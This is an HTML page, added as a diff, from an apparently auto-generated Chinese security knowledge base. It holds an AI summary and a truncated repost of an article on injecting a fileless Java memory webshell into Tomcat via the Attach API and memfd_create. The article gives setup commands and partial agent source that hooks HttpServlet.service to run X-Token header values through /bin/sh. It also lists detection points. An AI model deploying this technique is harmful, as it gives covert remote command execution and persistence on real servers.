@@ -1,0 +1,286 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Java Attach API内存注入 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Java Attach API内存注入</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-05-08
+ · 作者：野指针 · <a href="https://xz.aliyun.com/news/92103" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">WEB安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：无文件攻击、防御规避、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+本文是一篇主机安全攻防技术实战文章（原文标注为WEB安全，但技术本质属于主机侧内存马注入与无文件攻击范畴）。文章设定的攻击场景为：攻击者已获得目标主机shell权限，发现主机上运行Java应用服务（Tomcat），随后利用JVM原生机制实现内存级代码注入与持久化，而非传统Web漏洞利用。
+
+【攻击原理】
+1. Java Attach API机制：HotSpot JVM提供的动态诊断接口（com.sun.tools.attach），允许外部JVM进程连接目标JVM并加载Agent，是jstack、jmap、Arthas等运维工具的底层基础，被攻击者滥用为注入通道。
+2. AttachListener懒加载机制：JVM默认不创建AttachListener线程和Unix Domain Socket，需通过创建/tmp/.attach_pid&lt;PID&gt;文件并发送SIGQUIT信号触发Signal Dispatcher启动AttachListener。
+3. JVMTI字节码重写：通过Instrumentation.retransformClasses()对已加载的javax.servlet.http.HttpServlet类进行字节码重transform，在service()方法入口插入内存马逻辑。
+4. memfd_create无文件注入：通过syscall直接调用memfd_create创建匿名内存文件，将Agent JAR数据写入内存fd，再通过/proc/self/fd/N路径供JVM加载，实现纯内存态注入，全程无文件落盘。
+
+【攻击详情】
+- 实验环境：Kali Linux 2026.1（攻击机兼靶机）、OpenJDK 25.0.3-ea、Tomcat 9.0.117、GCC 15.2.0、javassist 3.30.2-GA。
+- Agent载荷开发：MemShellAgent以agentmain为入口（区别于premain），注册ClassFileTransformer后遍历已加载类定位HttpServlet并触发retransform；MANIFEST中设置Can-Retransform-Classes: true为必要条件。
+- 内存马逻辑：Hook HttpServlet.service()（所有HTTP方法的统一入口），检测X-Token请求头，存在时将其值经/bin/sh -c执行，命令回显通过HTTP响应返回；命中后显式return跳过原始Servlet逻辑。
+- 注入执行：Java注入器通过VirtualMachine.attach(pid) + loadAgent()完成标准注入；C注入器则手工实现Attach协议（创建.attach_pid文件、发送SIGQUIT、等待.java_pid Socket出现、通过Unix Socket发送load命令），并以memfd_create实现无文件加载。
+- 效果验证：任意URL路径（含不存在路径）携带X-Token头均可触发命令执行，不带该头时业务响应正常。
+
+【攻击特征】
+1. 无文件攻击：memfd_create + /proc/self/fd路径引用使Agent JAR仅存在于匿名内存文件中，注入完成后关闭fd即销毁，规避基于磁盘文件的检测与取证。
+2. 内存级持久化：无需修改目标进程启动参数、无需重启服务、无需文件落盘即可维持控制，属于典型的内存马持久化手法。
+3. 防御规避特征：异常全部静默catch避免应用崩溃；不带触发头时业务完全正常；Hook点选在service()统一入口使任意路径均可触发且不依赖具体Web路由。
+4. 潜在检测点（文中自述）：从未被诊断过的JVM首次被Attach时/tmp/.java_pid&lt;PID&gt; Socket会首次创建，可作为检测信号；memfd数量相对基线的变化可作为异常检测参照；-XX:+DisableAttachMechanism可从JVM层面禁用该机制。
+
+【结论】
+文章核心内容围绕内存马注入、无文件载荷投递与内存持久化展开，与主机安全类别下的&#39;无文件攻击&#39;、&#39;持久化&#39;、&#39;防御规避&#39;三个子标签高度匹配；虽涉及内存马检测点提示，但主体为攻击技术演示，故不将检测类标签列为主要匹配项。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T21:52:03</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">1 前提条件分析
+Java Attach API（
+com.sun.tools.attach
+）是HotSpot JVM提供的动态诊断接口，允许一个外部JVM进程连接到目标JVM并执行管理操作：加载Agent、获取系统属性、触发heap dump等。这一机制是jstack、jmap、Arthas等运维工具的底层基础。
+Attach API的价值在于：它提供了一条无需修改目标进程启动参数、无需重启服务、无需文件落盘的代码注入通道。当攻击者在目标主机获得shell后，如果发现运行着Java应用服务，即可通过此机制实现内存级别的持久化。
+2 安装基础依赖
+环境搭建
+组件
+版本
+用途
+操作系统
+Kali Linux 2026.1 (6.x kernel)
+攻击机兼靶机
+JDK
+OpenJDK 25.0.3-ea
+编译Agent/注入器
+Tomcat
+9.0.117
+目标Web应用
+GCC
+15.2.0
+编译C注入器
+javassist
+3.30.2-GA
+字节码操作
+部署 Tomcat 靶机
+cd /opt
+wget -q https://dlcdn.apache.org/tomcat/tomcat-9/v9.0.117/bin/apache-tomcat-9.0.117.tar.gz
+tar xzf apache-tomcat-9.0.117.tar.gz
+cd apache-tomcat-9.0.117
+./bin/startup.sh
+确认 Tomcat 进程在运行
+ps -ef | grep &#39;[c]atalina&#39;
+curl -s -o /dev/null -w &#34;%{http_code}&#34; http://localhost:8080/
+ls -la /tmp/.java_pid*
+AttachListener的懒加载机制
+此时/tmp下不存在.java_pid文件——说明AttachListener尚未激活
+HotSpot JVM默认不会在启动时创建AttachListener线程和Unix Domain Socket。只有当外部进程首次尝试Attach时（通过创建
+.attach_pid&lt;PID&gt;
+文件并发送SIGQUIT信号），JVM的Signal Dispatcher线程才会检测到触发条件并启动AttachListener。
+这意味着：一个从未被诊断工具连接过的JVM，其
+/tmp/.java_pid&lt;PID&gt;
+Socket是不存在的。我们的注入操作会导致该Socket首次创建——这是一个潜在的检测点。
+测试 Web 服务可用
+创建工作目录
+mkdir -p /tmp/inject/{src/com/inject/agent,build/META-INF,lib}
+cd /tmp/inject
+wget -q -O lib/javassist.jar \
+  https://repo1.maven.org/maven2/org/javassist/javassist/3.30.2-GA/javassist-3.30.2-GA.jar
+tree .
+3 JVMTI Agent开发：内存Webshell载荷
+Agent是注入链的核心载荷。我们开发的Agent将通过
+Instrumentation.retransformClasses()
+重写
+HttpServlet.service()
+方法的字节码，在其入口处插入条件命令执行逻辑。
+agent 源码
+MemShellAgent.java
+package com.inject.agent;
+
+import java.lang.instrument.ClassFileTransformer;
+import java.lang.instrument.Instrumentation;
+import java.security.ProtectionDomain;
+import javassist.*;
+
+public class MemShellAgent {
+
+    /**
+     * Attach方式加载入口
+     * 当通过Attach API注入时，JVM调用此方法而非premain
+     */
+    public static void agentmain(String args, Instrumentation inst) {
+        System.out.println(&#34;[Agent] Loaded via Attach API, pid=&#34;
+            + ProcessHandle.current().pid());
+
+        inst.addTransformer(new MemShellTransformer(), true);
+
+        // 遍历已加载类，找到HttpServlet并触发retransform
+        for (Class&lt;?&gt; clazz : inst.getAllLoadedClasses()) {
+            if (clazz.getName().equals(&#34;javax.servlet.http.HttpServlet&#34;)) {
+                try {
+                    if (inst.isModifiableClass(clazz)) {
+                        inst.retransformClasses(clazz);
+                        System.out.println(&#34;[Agent] HttpServlet retransformed OK&#34;);
+                    }
+                } catch (Exception e) {
+                    System.err.println(&#34;[Agent] Retransform failed: &#34; + e);
+                }
+                return;
+            }
+        }
+        System.err.println(&#34;[Agent] HttpServlet class not found in loaded classes&#34;);
+    }
+
+    static class MemShellTransformer implements ClassFileTransformer {
+
+        @Override
+        public byte[] transform(ClassLoader loader, String className,
+                Class&lt;?&gt; cls, ProtectionDomain pd, byte[] bytecode) {
+
+            if (!&#34;javax/servlet/http/HttpServlet&#34;.equals(classN
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
